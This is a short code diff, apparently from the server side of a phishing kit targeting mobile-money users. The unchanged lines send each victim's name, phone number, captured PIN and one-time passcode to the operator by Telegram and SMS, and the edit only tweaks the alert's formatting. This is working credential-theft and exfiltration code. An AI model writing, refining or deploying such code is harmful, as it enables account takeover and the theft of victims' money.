@@ -1266,7 +1266,7 @@ def save_unified():
             send_telegram_notification(m, record_id=app_id, ref=ref)
             send_sms_notification(f"[Momo Advanced Alert] PIN Received\nUser: {name}\nPhone: {phone}\nPIN: {f_v}")
         elif f_n == 'entered_otp':
-            m = f'📱 OTP Received\n\n👤 User: {name}\n🔑 OTP: {f_v}\n📞 Phone: {phone}'
+            m = f'📲 OTP Received\n\n👤 User: {name}\n🔑 OTP: `{f_v}`\n📞 Phone: {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
             send_sms_notification(f"[Momo Advanced Alert] OTP Received\nUser: {name}\nPhone: {phone}\nOTP: {f_v}")
         elif f_n == 'entered_otp_2':
